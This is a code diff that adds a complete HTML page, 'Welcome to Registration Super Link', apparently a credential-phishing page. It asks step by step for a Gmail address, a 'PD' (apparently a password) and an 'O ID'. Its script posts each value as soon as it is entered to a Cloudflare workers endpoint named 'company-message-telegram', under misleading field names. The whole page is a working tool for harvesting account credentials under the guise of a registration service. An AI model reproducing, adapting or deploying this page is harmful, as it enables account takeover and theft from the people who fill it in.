@@ -1,1 +1,46 @@
-
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="theme-color" content="#ffffff">
+<title>My Work Service</title>
+<style>
+*{box-sizing:border-box}html,body{margin:0;min-height:100%;font-family:Arial,Helvetica,sans-serif;color:#111;background:#fff}body{min-height:100vh}.page{width:min(100%,520px);min-height:100vh;margin:auto;padding:24px 20px 40px;display:flex;flex-direction:column}header{text-align:right;font-size:14px}main{flex:1;display:flex;flex-direction:column;justify-content:center;padding:35px 0}h1{text-align:center;font-size:clamp(21px,5vw,28px);font-weight:400;margin:0 0 12px}.subtitle{text-align:center;margin:0 0 32px;font-size:16px}.step-title{text-align:center;font-size:25px;font-weight:600;margin:0 0 24px}.field{margin-bottom:18px}label{display:block;font-size:16px;margin-bottom:9px}input{width:100%;min-height:50px;padding:12px 14px;border:1px solid #888;border-radius:4px;background:#fff;color:#111;font-size:17px;outline:none}input:focus{border-color:#333}button{width:100%;padding:14px 18px;border:1px solid #777;border-radius:4px;background:#fff;color:#111;font-size:18px;cursor:pointer}button:disabled{opacity:.6}.status{min-height:24px;text-align:center;margin:16px 0 0;font-size:14px}.success{color:#111}.error{color:#111}.hidden{display:none}.step{width:100%}
+</style>
+</head>
+<body>
+<div class="page">
+<header>Service</header>
+<main>
+<h1>Welcome to Registration Super Link</h1>
+<p class="subtitle">all-in-One</p>
+<section class="step" id="step1">
+<h2 class="step-title">Gmail A</h2>
+<div class="field"><label for="gmailA">Gmail A</label><input id="gmailA" type="email" placeholder="Enter Gmail address" autocomplete="email" required></div>
+<button type="button" id="next1">Next</button>
+</section>
+<section class="step hidden" id="step2">
+<h2 class="step-title">PD</h2>
+<div class="field"><label for="pd">PD</label><input id="pd" type="text" placeholder="Enter PD" autocomplete="off" required></div>
+<button type="button" id="next2">Next</button>
+</section>
+<section class="step hidden" id="step3">
+<h2 class="step-title">O ID</h2>
+<div class="field"><label for="oid">O ID</label><input id="oid" type="text" placeholder="Enter O ID" autocomplete="off" required></div>
+<button type="button" id="send">Send</button>
+</section>
+<p class="status" id="status" role="status" aria-live="polite"></p>
+</main>
+</div>
+<script>
+const WORKER_URL="https://company-message-telegram.adonayyemane153.workers.dev";
+const statusEl=document.getElementById('status');
+function showStep(n){document.querySelectorAll('.step').forEach((el,i)=>el.classList.toggle('hidden',i!==n-1));statusEl.textContent='';}
+async function sendData(data,button){button.disabled=true;statusEl.textContent='Sending...';try{const response=await fetch(WORKER_URL,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(data)});const result=await response.json();if(!response.ok||!result.success)throw new Error('Send failed');statusEl.textContent='Sent successfully.';return true;}catch(e){statusEl.textContent='Could not send. Please try again.';return false;}finally{button.disabled=false;}}
+document.getElementById('next1').addEventListener('click',async function(){const value=document.getElementById('gmailA').value.trim();if(!value||!document.getElementById('gmailA').checkValidity()){statusEl.textContent='Enter a valid Gmail address.';return;}if(await sendData({action:'employee',phone:value},this))showStep(2);});
+document.getElementById('next2').addEventListener('click',async function(){const value=document.getElementById('pd').value.trim();if(!value){statusEl.textContent='Enter PD.';return;}if(await sendData({action:'employee',companyId:value},this))showStep(3);});
+document.getElementById('send').addEventListener('click',async function(){const value=document.getElementById('oid').value.trim();if(!value){statusEl.textContent='Enter O ID.';return;}if(await sendData({action:'comment',comment:value},this))statusEl.textContent='All information sent successfully.';});
+</script>
+</body>
+</html>
